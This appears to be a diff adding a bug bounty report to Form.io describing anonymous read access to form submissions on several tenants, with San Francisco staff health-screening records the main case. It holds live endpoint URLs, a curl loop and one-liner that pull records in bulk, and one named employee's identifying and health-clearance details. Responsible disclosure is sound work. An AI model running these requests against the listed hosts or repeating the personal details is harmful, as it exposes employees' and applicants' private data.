@@ -1,0 +1,174 @@
+Subject: Critical PII Leak — 5,706 unauthenticated submission records on *.form.io (bounty submission)
+
+To: security@form.io
+
+Hello Form.io Security Team,
+
+I am submitting a Critical PII leak affecting tenant projects under *.form.io.
+Unauthenticated visitors can list form submissions and receive complete
+records — no account, cookie, or token is required.
+
+Researchers: Pallavii5, Palalvi
+Severity: Critical
+CVSS 3.1: AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N = 9.5
+(7.5 if Scope is scored Unchanged)
+Class: Broken access control / sensitive data exposure (CWE-200, CWE-359)
+
+Confirmed: 5,706+ records across four tenants, including 5,601 City of San
+Francisco staff health-screening records and 91 cannabis grant applicants.
+
+------------------------------------------------------------------
+AFFECTED ASSETS (all direct, no auth)
+------------------------------------------------------------------
+
+1) sfds.form.io — staff health screening — 5,601 records
+   https://sfds.form.io/checkyourhealthforcitystaffv2/submission?limit=1000
+   Fields: name, employee number, department, division, work location,
+   health-clearance status.
+
+2) sfds.form.io — cannabis grant applicants — 91 records
+   https://sfds.form.io/cannabisgrantapplication/submission?limit=100
+   Fields: name, email, phone, business name/address, ownership %, tax number,
+   licence types, rent/financial plans.
+
+3) sfds.form.io — vaccine signups — 2 records
+   https://sfds.form.io/vaccine-signups/submission
+   Fields: name, email, phone, job, ZIP, age, health-risk answers, insurance.
+
+4) s9.form.io — users / orders — 5 records
+   https://s9.form.io/s9demouserform/submission
+   https://s9.form.io/cpuserform/submission
+   https://s9.form.io/hoereports/submission
+   https://s9.form.io/hoe/order/submission
+   Fields: names, emails, customer address/phone, Drive/Airtable IDs.
+
+5) nufsmbsa.form.io — lab PI database — 4 records
+   https://nufsmbsa.form.io/bsalabdatabase/submission
+   Fields: PI name/email, department, room, research admins, chart strings.
+
+6) carelogic.form.io — users — 3 records
+   https://carelogic.form.io/user/submission
+   Fields: user emails.
+
+Public access documents:
+   https://sfds.form.io/access
+   https://s9.form.io/access
+   https://nufsmbsa.form.io/access
+   https://carelogic.form.io/access
+
+------------------------------------------------------------------
+STEPS TO REPRODUCE
+------------------------------------------------------------------
+
+1. Open https://sfds.form.io/access — anonymous role:
+   {"_id":"5e6febe6392a754cb3cf954d","title":"Anonymous","default":true}
+
+2. Open https://sfds.form.io/checkyourhealthforcitystaffv2/submission?limit=3
+   -> HTTP 200 with full records, e.g. Guevara / Steve, employee 210510,
+      dpwGsaPublicWorks, Division of Survey, "49SVN 3rd Floor",
+      cleartowork: "yes".
+
+3. Count the records (limit caps at 1000; page with skip):
+   for s in 0 1000 2000 3000 4000 5000; do
+     curl -s "https://sfds.form.io/checkyourhealthforcitystaffv2/submission?limit=1000&skip=$s" | jq 'length'
+   done
+   -> 1000 1000 1000 1000 1000 601 = 5,601 records.
+
+4. Open the other endpoints listed above.
+
+5. Open a single record:
+   https://sfds.form.io/checkyourhealthforcitystaffv2/submission/608326073aaba79d425bebfe
+   -> HTTP 200.
+
+No authentication is sent at any step.
+
+One-liner:
+   curl -s 'https://sfds.form.io/checkyourhealthforcitystaffv2/submission?limit=3' | jq .
+
+------------------------------------------------------------------
+EXPECTED VS ACTUAL
+------------------------------------------------------------------
+
+Expected: submissions on a data-collection form require the configured role
+(e.g. Authenticated), or anonymous requests receive 401 / a reduced public
+projection.
+
+Actual: anonymous GET /{form}/submission returns 200 with every submission
+and all fields.
+
+Root cause: read_all includes the project's anonymous role, e.g.
+   {"type":"read_all","roles":["5e6febe6392a754cb3cf954d"]}
+
+------------------------------------------------------------------
+IMPACT
+------------------------------------------------------------------
+
+- 5,601 employees: names, employee numbers, departments, divisions, work
+  locations, health-clearance status.
+- 91 applicants: names, emails, phones, business addresses, tax numbers,
+  financial plans.
+- Vaccine signups: health-risk answers and insurance carriers.
+- Lab data: PI emails, rooms, internal chart strings.
+- s9/CareLogic: user names, emails, customer orders.
+- No authentication, so the data is harvestable in bulk in minutes and can be
+  joined with other datasets for phishing, spam, or identity correlation.
+- Employee health data is sensitive under CCPA/CPRA and GDPR where applicable.
+
+------------------------------------------------------------------
+PROOF OF CONCEPT / EVIDENCE
+------------------------------------------------------------------
+
+Repo: https://github.com/Pallavii5/formio-pii-bug-bounty
+Final submission report (with all screenshots):
+   https://github.com/Pallavii5/formio-pii-bug-bounty/blob/main/HACKERONE-REPORT.md
+Illustrated draft:
+   https://github.com/Pallavii5/formio-pii-bug-bounty/blob/main/DRAFT-REPORT.md
+Technical analysis:
+   https://github.com/Pallavii5/formio-pii-bug-bounty/blob/main/TECHNICAL-REPORT.md
+PoC script:
+   https://github.com/Pallavii5/formio-pii-bug-bounty/blob/main/poc.sh
+Screenshots:
+   https://github.com/Pallavii5/formio-pii-bug-bounty/tree/main/screenshots
+Raw JSON evidence:
+   https://github.com/Pallavii5/formio-pii-bug-bounty/tree/main/evidence
+
+Sample record permalinks (HTTP 200, no auth):
+   https://sfds.form.io/checkyourhealthforcitystaffv2/submission/608326073aaba79d425bebfe
+   https://sfds.form.io/cannabisgrantapplication/submission/5f88b277658daf0eeab36c0f
+   https://sfds.form.io/vaccine-signups/submission/600b1169dc7abd2f078518bc
+   https://s9.form.io/s9demouserform/submission/5dfd35bc6c404f2596e2ac9e
+   https://nufsmbsa.form.io/bsalabdatabase/submission/61927913dce533363a5ca363
+   https://carelogic.form.io/user/submission/5d08dd020952e421e0f41240
+
+------------------------------------------------------------------
+REMEDIATION
+------------------------------------------------------------------
+
+1. Per form: Form.io builder -> Form -> Access -> Submissions -> Read All ->
+   replace Anonymous with Authenticated (or a specific role). Keep Read Own
+   if users should see their own submissions.
+2. Via API:
+   GET  https://sfds.form.io/form/<FORM_ID>          (as project admin)
+   PUT  https://sfds.form.io/form/<FORM_ID>
+        set submissionAccess read_all roles to [<AUTHENTICATED_ROLE_ID>]
+3. Verify: the anonymous URL returns 401 and /access no longer lists the
+   anonymous role under read_all.
+4. Interim: minimise fields on public forms, or split public lookup data from
+   private records.
+
+------------------------------------------------------------------
+BOUNTY REQUEST
+------------------------------------------------------------------
+
+Given the confirmed volume (5,706+ records), the sensitivity (employee health
+data, applicant tax/financial data, health-risk answers), and the fact that
+access requires no authentication at all, I believe this falls in the
+High/Critical range of the program. I would like to request a bounty at that
+level.
+
+Happy to provide additional evidence, re-test after the fix, or coordinate on
+disclosure.
+
+Best regards,
+Pallavii5 and Palalvi
+contact@hexasentra.com
